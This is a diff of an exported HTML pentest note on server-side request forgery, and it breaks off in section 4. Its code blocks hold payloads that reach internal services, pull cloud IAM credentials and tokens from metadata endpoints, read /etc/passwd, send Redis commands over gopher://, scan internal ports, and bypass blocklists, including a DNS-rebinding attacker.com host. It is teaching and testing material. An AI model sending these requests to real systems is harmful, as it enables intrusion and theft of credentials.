@@ -3,7 +3,7 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-08-07 Fri 15:46 -->
+<!-- 2026-12-01 Tue 21:30 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Server-Side Request Forgery</title>
@@ -868,25 +868,25 @@ pre {
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#orgd35c6f9">1. Identifying SSRF</a></li>
-<li><a href="#orge057f14">2. Basic Exploitation</a>
+<li><a href="#orgabfc309">1. Identifying SSRF</a></li>
+<li><a href="#org3e75c9d">2. Basic Exploitation</a>
 <ul>
-<li><a href="#org5840cca">Internal Service Access</a></li>
-<li><a href="#org953b613">Cloud Metadata Endpoints</a></li>
-<li><a href="#orge318f40">Internal Port Scanning</a></li>
-<li><a href="#org50ac193">Alternative URL Schemes</a></li>
+<li><a href="#orgf6f8830">Internal Service Access</a></li>
+<li><a href="#org23fe088">Cloud Metadata Endpoints</a></li>
+<li><a href="#org4ba109f">Internal Port Scanning</a></li>
+<li><a href="#orgfdac4c4">Alternative URL Schemes</a></li>
 </ul>
 </li>
-<li><a href="#org1d95392">3. Bypass Techniques</a></li>
-<li><a href="#org73a8152">4. SSRF as Access Control Bypass</a>
+<li><a href="#orgea78341">3. Bypass Techniques</a></li>
+<li><a href="#org46ed810">4. SSRF as Access Control Bypass</a>
 <ul>
-<li><a href="#orgaf6d5dd">Case study — Operation Coldstart CTF</a></li>
+<li><a href="#org032a1ff">Case study — Operation Coldstart CTF</a></li>
 </ul>
 </li>
-<li><a href="#org4b46ccb">5. Blind SSRF</a></li>
-<li><a href="#org89ae20a">6. Testing Methodology</a></li>
-<li><a href="#org8ecfab1">7. Reporting Template</a></li>
-<li><a href="#org1529e20">Tips</a></li>
+<li><a href="#orga83051b">5. Blind SSRF</a></li>
+<li><a href="#orgac02293">6. Testing Methodology</a></li>
+<li><a href="#orge4f79ce">7. Reporting Template</a></li>
+<li><a href="#orgba0a6e2">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -906,9 +906,9 @@ Related: <a href="20260611T064753--web-application-testing-methodology__cybersec
          <a href="20260207T070540==cvss--common-vulnerability-scoring-system__concept_cybersecurity.html">CVSS</a>
          <a href="pentest/20260712T205856--operation-coldstart__ctf.html">Operation Coldstart CTF</a>
 </p>
-<div id="outline-container-orgd35c6f9" class="outline-2">
-<h2 id="orgd35c6f9">1. Identifying SSRF</h2>
-<div class="outline-text-2" id="text-orgd35c6f9">
+<div id="outline-container-orgabfc309" class="outline-2">
+<h2 id="orgabfc309">1. Identifying SSRF</h2>
+<div class="outline-text-2" id="text-orgabfc309">
 <p>
 Look for any parameter that causes the server to fetch a remote
 resource — URLs, hostnames, file paths, or IP addresses passed
@@ -916,15 +916,15 @@ to the server.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_d7e30982fc2a400c93d81e321e2005d5>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_95eeb648390a4ce3b631c3408abe8b27>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_d7e30982fc2a400c93d81e321e2005d5=document.querySelector('button[name=btn_d7e30982fc2a400c93d81e321e2005d5]');
-copyBtnbtn_d7e30982fc2a400c93d81e321e2005d5.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Common parameter names\nurl=, path=, src=, dest=, redirect=, uri=, image=,\nfetch=, load=, resource=, endpoint=, webhook=, callback=\n\n# Common features that trigger SSRF\n- Image/file import from URL\n- PDF generation from URL\n- Webhook configuration\n- URL preview / link unfurling\n- Remote resource fetching (RSS, API proxying)\n- XML processing (XXE can chain to SSRF)\n`);copyBtnbtn_d7e30982fc2a400c93d81e321e2005d5.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_d7e30982fc2a400c93d81e321e2005d5.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_95eeb648390a4ce3b631c3408abe8b27=document.querySelector('button[name=btn_95eeb648390a4ce3b631c3408abe8b27]');
+copyBtnbtn_95eeb648390a4ce3b631c3408abe8b27.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Common parameter names\nurl=, path=, src=, dest=, redirect=, uri=, image=,\nfetch=, load=, resource=, endpoint=, webhook=, callback=\n\n# Common features that trigger SSRF\n- Image/file import from URL\n- PDF generation from URL\n- Webhook configuration\n- URL preview / link unfurling\n- Remote resource fetching (RSS, API proxying)\n- XML processing (XXE can chain to SSRF)\n`);copyBtnbtn_95eeb648390a4ce3b631c3408abe8b27.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_95eeb648390a4ce3b631c3408abe8b27.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-text"># Common parameter names
+<pre class="src src-text"><code># Common parameter names
 url=, path=, src=, dest=, redirect=, uri=, image=,
 fetch=, load=, resource=, endpoint=, webhook=, callback=
 
@@ -935,27 +935,27 @@ fetch=, load=, resource=, endpoint=, webhook=, callback=
 - URL preview / link unfurling
 - Remote resource fetching (RSS, API proxying)
 - XML processing (XXE can chain to SSRF)
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orge057f14" class="outline-2">
-<h2 id="orge057f14">2. Basic Exploitation</h2>
-<div class="outline-text-2" id="text-orge057f14">
+<div id="outline-container-org3e75c9d" class="outline-2">
+<h2 id="org3e75c9d">2. Basic Exploitation</h2>
+<div class="outline-text-2" id="text-org3e75c9d">
 </div>
-<div id="outline-container-org5840cca" class="outline-3">
-<h3 id="org5840cca">Internal Service Access</h3>
-<div class="outline-text-3" id="text-org5840cca">
+<div id="outline-container-orgf6f8830" class="outline-3">
+<h3 id="orgf6f8830">Internal Service Access</h3>
+<div class="outline-text-3" id="text-orgf6f8830">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_88de68f907a347f698bd6778c0a7d424>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_851b819fbab94dc98f55f25c93e6f437>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_88de68f907a347f698bd6778c0a7d424=document.querySelector('button[name=btn_88de68f907a347f698bd6778c0a7d424]');
-copyBtnbtn_88de68f907a347f698bd6778c0a7d424.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Test for basic SSRF — replace URL with localhost\nGET /fetch?url=http://localhost/\nGET /fetch?url=http://127.0.0.1/\nGET /fetch?url=http://0.0.0.0/\n\n# Access internal admin panels\nGET /fetch?url=http://localhost:8080/admin\nGET /fetch?url=http://127.0.0.1:8080/admin\nGET /fetch?url=http://192.168.1.1/admin\n\n# Internal service discovery\nGET /fetch?url=http://127.0.0.1:6379/    # Redis\nGET /fetch?url=http://127.0.0.1:9200/    # Elasticsearch\nGET /fetch?url=http://127.0.0.1:27017/   # MongoDB\nGET /fetch?url=http://127.0.0.1:5601/    # Kibana\n`);copyBtnbtn_88de68f907a347f698bd6778c0a7d424.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_88de68f907a347f698bd6778c0a7d424.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_851b819fbab94dc98f55f25c93e6f437=document.querySelector('button[name=btn_851b819fbab94dc98f55f25c93e6f437]');
+copyBtnbtn_851b819fbab94dc98f55f25c93e6f437.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Test for basic SSRF — replace URL with localhost\nGET /fetch?url=http://localhost/\nGET /fetch?url=http://127.0.0.1/\nGET /fetch?url=http://0.0.0.0/\n\n# Access internal admin panels\nGET /fetch?url=http://localhost:8080/admin\nGET /fetch?url=http://127.0.0.1:8080/admin\nGET /fetch?url=http://192.168.1.1/admin\n\n# Internal service discovery\nGET /fetch?url=http://127.0.0.1:6379/    # Redis\nGET /fetch?url=http://127.0.0.1:9200/    # Elasticsearch\nGET /fetch?url=http://127.0.0.1:27017/   # MongoDB\nGET /fetch?url=http://127.0.0.1:5601/    # Kibana\n`);copyBtnbtn_851b819fbab94dc98f55f25c93e6f437.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_851b819fbab94dc98f55f25c93e6f437.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Test for basic SSRF &#8212; replace URL with localhost
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Test for basic SSRF &#8212; replace URL with localhost
 </span>GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-variable);">url</span>=http://localhost/
 GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-variable);">url</span>=http://127.0.0.1/
 GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-variable);">url</span>=http://0.0.0.0/
@@ -970,28 +970,28 @@ GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-v
 </span>GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-variable);">url</span>=http://127.0.0.1:9200/    <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Elasticsearch
 </span>GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-variable);">url</span>=http://127.0.0.1:27017/   <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">MongoDB
 </span>GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-variable);">url</span>=http://127.0.0.1:5601/    <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Kibana</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org953b613" class="outline-3">
-<h3 id="org953b613">Cloud Metadata Endpoints</h3>
-<div class="outline-text-3" id="text-org953b613">
+<div id="outline-container-org23fe088" class="outline-3">
+<h3 id="org23fe088">Cloud Metadata Endpoints</h3>
+<div class="outline-text-3" id="text-org23fe088">
 <p>
 High impact — IAM credentials from metadata APIs allow lateral
 movement to cloud infrastructure.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_94a4a206a9084f599d4c92a249327b52>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_2cfa14bacda44ca290ec6194f93efe0f>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_94a4a206a9084f599d4c92a249327b52=document.querySelector('button[name=btn_94a4a206a9084f599d4c92a249327b52]');
-copyBtnbtn_94a4a206a9084f599d4c92a249327b52.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# AWS — IMDSv1 (no token required)\nGET /fetch?url=http://169.254.169.254/latest/meta-data/\nGET /fetch?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/\nGET /fetch?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/<role-name>\n# Returns: AccessKeyId, SecretAccessKey, Token\n\n# AWS — alternative addresses\nGET /fetch?url=http://[fd00:ec2::254]/latest/meta-data/   # IPv6\nGET /fetch?url=http://169.254.169.254/latest/user-data     # userdata often contains secrets\n\n# Azure\nGET /fetch?url=http://169.254.169.254/metadata/instance?api-version=2021-02-01\n# Requires: Metadata: true header — may need Burp to inject\n\n# GCP\nGET /fetch?url=http://metadata.google.internal/computeMetadata/v1/\nGET /fetch?url=http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token\n# Requires: Metadata-Flavor: Google header\n`);copyBtnbtn_94a4a206a9084f599d4c92a249327b52.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_94a4a206a9084f599d4c92a249327b52.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_2cfa14bacda44ca290ec6194f93efe0f=document.querySelector('button[name=btn_2cfa14bacda44ca290ec6194f93efe0f]');
+copyBtnbtn_2cfa14bacda44ca290ec6194f93efe0f.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# AWS — IMDSv1 (no token required)\nGET /fetch?url=http://169.254.169.254/latest/meta-data/\nGET /fetch?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/\nGET /fetch?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/<role-name>\n# Returns: AccessKeyId, SecretAccessKey, Token\n\n# AWS — alternative addresses\nGET /fetch?url=http://[fd00:ec2::254]/latest/meta-data/   # IPv6\nGET /fetch?url=http://169.254.169.254/latest/user-data     # userdata often contains secrets\n\n# Azure\nGET /fetch?url=http://169.254.169.254/metadata/instance?api-version=2021-02-01\n# Requires: Metadata: true header — may need Burp to inject\n\n# GCP\nGET /fetch?url=http://metadata.google.internal/computeMetadata/v1/\nGET /fetch?url=http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token\n# Requires: Metadata-Flavor: Google header\n`);copyBtnbtn_2cfa14bacda44ca290ec6194f93efe0f.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_2cfa14bacda44ca290ec6194f93efe0f.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">AWS &#8212; IMDSv1 (no token required)
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">AWS &#8212; IMDSv1 (no token required)
 </span>GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-variable);">url</span>=http://169.254.169.254/latest/meta-data/
 GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-variable);">url</span>=http://169.254.169.254/latest/meta-data/iam/security-credentials/
 GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-variable);">url</span>=http://169.254.169.254/latest/meta-data/iam/security-credentials/&lt;role-name&gt;
@@ -1009,28 +1009,28 @@ GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-v
 </span>GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-variable);">url</span>=http://metadata.google.internal/computeMetadata/v1/
 GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-variable);">url</span>=http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Requires: Metadata-Flavor: Google header</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orge318f40" class="outline-3">
-<h3 id="orge318f40">Internal Port Scanning</h3>
-<div class="outline-text-3" id="text-orge318f40">
+<div id="outline-container-org4ba109f" class="outline-3">
+<h3 id="org4ba109f">Internal Port Scanning</h3>
+<div class="outline-text-3" id="text-org4ba109f">
 <p>
 Use SSRF to enumerate what is running on internal hosts. Infer
 open/closed from response time or error message differences.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_a945842ff6d54756896cef855528b43d>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_39647b7c95c64696b36acf6ee00de5c6>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_a945842ff6d54756896cef855528b43d=document.querySelector('button[name=btn_a945842ff6d54756896cef855528b43d]');
-copyBtnbtn_a945842ff6d54756896cef855528b43d.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Systematically probe ports — observe response differences\nGET /fetch?url=http://192.168.1.10:22    # SSH — connection refused vs timeout\nGET /fetch?url=http://192.168.1.10:80    # HTTP\nGET /fetch?url=http://192.168.1.10:443   # HTTPS\nGET /fetch?url=http://192.168.1.10:3306  # MySQL\nGET /fetch?url=http://192.168.1.10:5432  # PostgreSQL\n\n# Automate with Burp Intruder — payload list of ports\n# Cluster bomb: IP addresses × ports\n# Observe: response size, time, error message to distinguish open/closed\n`);copyBtnbtn_a945842ff6d54756896cef855528b43d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a945842ff6d54756896cef855528b43d.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_39647b7c95c64696b36acf6ee00de5c6=document.querySelector('button[name=btn_39647b7c95c64696b36acf6ee00de5c6]');
+copyBtnbtn_39647b7c95c64696b36acf6ee00de5c6.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Systematically probe ports — observe response differences\nGET /fetch?url=http://192.168.1.10:22    # SSH — connection refused vs timeout\nGET /fetch?url=http://192.168.1.10:80    # HTTP\nGET /fetch?url=http://192.168.1.10:443   # HTTPS\nGET /fetch?url=http://192.168.1.10:3306  # MySQL\nGET /fetch?url=http://192.168.1.10:5432  # PostgreSQL\n\n# Automate with Burp Intruder — payload list of ports\n# Cluster bomb: IP addresses × ports\n# Observe: response size, time, error message to distinguish open/closed\n`);copyBtnbtn_39647b7c95c64696b36acf6ee00de5c6.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_39647b7c95c64696b36acf6ee00de5c6.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Systematically probe ports &#8212; observe response differences
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Systematically probe ports &#8212; observe response differences
 </span>GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-variable);">url</span>=http://192.168.1.10:22    <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">SSH &#8212; connection refused vs timeout
 </span>GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-variable);">url</span>=http://192.168.1.10:80    <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">HTTP
 </span>GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-variable);">url</span>=http://192.168.1.10:443   <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">HTTPS
@@ -1040,23 +1040,23 @@ let res = copyTextToClipboard(`# Systematically probe ports — observe response
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Automate with Burp Intruder &#8212; payload list of ports
 </span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Cluster bomb: IP addresses &#215; ports
 </span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Observe: response size, time, error message to distinguish open/closed</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org50ac193" class="outline-3">
-<h3 id="org50ac193">Alternative URL Schemes</h3>
-<div class="outline-text-3" id="text-org50ac193">
+<div id="outline-container-orgfdac4c4" class="outline-3">
+<h3 id="orgfdac4c4">Alternative URL Schemes</h3>
+<div class="outline-text-3" id="text-orgfdac4c4">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_2057ef8f01fc4ba39b3d54a0c648cb4e>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_5ef54f344e0c456697ede5ffa190bc3d>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_2057ef8f01fc4ba39b3d54a0c648cb4e=document.querySelector('button[name=btn_2057ef8f01fc4ba39b3d54a0c648cb4e]');
-copyBtnbtn_2057ef8f01fc4ba39b3d54a0c648cb4e.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# File read (if file:// not blocked)\nGET /fetch?url=file:///etc/passwd\nGET /fetch?url=file:///C:/Windows/win.ini\n\n# Gopher — send arbitrary TCP to non-HTTP services\n# Redis command via Gopher\nGET /fetch?url=gopher://127.0.0.1:6379/_*1%0D%0A$4%0D%0AINFO%0D%0A\n\n# Dict protocol — finger internal services\nGET /fetch?url=dict://127.0.0.1:6379/info\n`);copyBtnbtn_2057ef8f01fc4ba39b3d54a0c648cb4e.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_2057ef8f01fc4ba39b3d54a0c648cb4e.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_5ef54f344e0c456697ede5ffa190bc3d=document.querySelector('button[name=btn_5ef54f344e0c456697ede5ffa190bc3d]');
+copyBtnbtn_5ef54f344e0c456697ede5ffa190bc3d.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# File read (if file:// not blocked)\nGET /fetch?url=file:///etc/passwd\nGET /fetch?url=file:///C:/Windows/win.ini\n\n# Gopher — send arbitrary TCP to non-HTTP services\n# Redis command via Gopher\nGET /fetch?url=gopher://127.0.0.1:6379/_*1%0D%0A$4%0D%0AINFO%0D%0A\n\n# Dict protocol — finger internal services\nGET /fetch?url=dict://127.0.0.1:6379/info\n`);copyBtnbtn_5ef54f344e0c456697ede5ffa190bc3d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_5ef54f344e0c456697ede5ffa190bc3d.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">File read (if file:// not blocked)
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">File read (if file:// not blocked)
 </span>GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-variable);">url</span>=file:///etc/passwd
 GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-variable);">url</span>=file:///C:/Windows/win.ini
 
@@ -1066,28 +1066,28 @@ GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-v
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Dict protocol &#8212; finger internal services
 </span>GET /fetch?<span style="color: var(--clr-variable); background-color: var(--bg-variable);">url</span>=dict://127.0.0.1:6379/info
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
 </div>
-<div id="outline-container-org1d95392" class="outline-2">
-<h2 id="org1d95392">3. Bypass Techniques</h2>
-<div class="outline-text-2" id="text-org1d95392">
+<div id="outline-container-orgea78341" class="outline-2">
+<h2 id="orgea78341">3. Bypass Techniques</h2>
+<div class="outline-text-2" id="text-orgea78341">
 <p>
 Applications often implement blocklists. Bypass attempts:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_7417aa3885e94b42abe0783056918404>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_081aaddadf4d4582aaeacdf9c5e5c84f>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_7417aa3885e94b42abe0783056918404=document.querySelector('button[name=btn_7417aa3885e94b42abe0783056918404]');
-copyBtnbtn_7417aa3885e94b42abe0783056918404.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Alternative representations of 127.0.0.1\nhttp://2130706433/           # decimal\nhttp://0x7f000001/           # hex\nhttp://0177.0.0.1/           # octal\nhttp://127.1/                # short form\nhttp://[::1]/                # IPv6 loopback\nhttp://[::]/ \n\n# DNS rebinding — point your domain to 127.0.0.1\nhttp://attacker.com/         # resolves to 127.0.0.1\n\n# URL encoding\nhttp://%31%32%37%2e%30%2e%30%2e%31/   # 127.0.0.1 encoded\n\n# Open redirect chaining\n# If app allows fetching from trusted domain that redirects:\nGET /fetch?url=https://trusted.com/redirect?to=http://169.254.169.254/\n\n# HTTPS bypass\nhttps://127.0.0.1/           # if only http:// is blocked\n\n# @ symbol trick\nhttp://expected.com@127.0.0.1/    # browser resolves to 127.0.0.1\n\n# Fragment trick\nhttp://127.0.0.1#expected.com\n`);copyBtnbtn_7417aa3885e94b42abe0783056918404.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_7417aa3885e94b42abe0783056918404.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_081aaddadf4d4582aaeacdf9c5e5c84f=document.querySelector('button[name=btn_081aaddadf4d4582aaeacdf9c5e5c84f]');
+copyBtnbtn_081aaddadf4d4582aaeacdf9c5e5c84f.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Alternative representations of 127.0.0.1\nhttp://2130706433/           # decimal\nhttp://0x7f000001/           # hex\nhttp://0177.0.0.1/           # octal\nhttp://127.1/                # short form\nhttp://[::1]/                # IPv6 loopback\nhttp://[::]/ \n\n# DNS rebinding — point your domain to 127.0.0.1\nhttp://attacker.com/         # resolves to 127.0.0.1\n\n# URL encoding\nhttp://%31%32%37%2e%30%2e%30%2e%31/   # 127.0.0.1 encoded\n\n# Open redirect chaining\n# If app allows fetching from trusted domain that redirects:\nGET /fetch?url=https://trusted.com/redirect?to=http://169.254.169.254/\n\n# HTTPS bypass\nhttps://127.0.0.1/           # if only http:// is blocked\n\n# @ symbol trick\nhttp://expected.com@127.0.0.1/    # browser resolves to 127.0.0.1\n\n# Fragment trick\nhttp://127.0.0.1#expected.com\n`);copyBtnbtn_081aaddadf4d4582aaeacdf9c5e5c84f.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_081aaddadf4d4582aaeacdf9c5e5c84f.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Alternative representations of 127.0.0.1
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Alternative representations of 127.0.0.1
 </span>http://2130706433/           <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">decimal
 </span>http://0x7f000001/           <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">hex
 </span>http://0177.0.0.1/           <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">octal
@@ -1113,13 +1113,13 @@ let res = copyTextToClipboard(`# Alternative representations of 127.0.0.1\nhttp:
 </span>
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Fragment trick
 </span>http://127.0.0.1#expected.com
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org73a8152" class="outline-2">
-<h2 id="org73a8152">4. SSRF as Access Control Bypass</h2>
-<div class="outline-text-2" id="text-org73a8152">
+<div id="outline-container-org46ed810" class="outline-2">
+<h2 id="org46ed810">4. SSRF as Access Control Bypass</h2>
+<div class="outline-text-2" id="text-org46ed810">
 <p>
 Not all SSRF impact comes from reaching services the attacker
 couldn't otherwise name — sometimes the allow-list is airtight
@@ -1142,15 +1142,15 @@ target was internal by design.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_c7af105a86144b28aebf3e253c0a9429>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_ba58c35eaf544a31bece7ad33a47aa41>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_c7af105a86144b28aebf3e253c0a9429=document.querySelector('button[name=btn_c7af105a86144b28aebf3e253c0a9429]');
-copyBtnbtn_c7af105a86144b28aebf3e253c0a9429.addEventListener('click', function(event) {
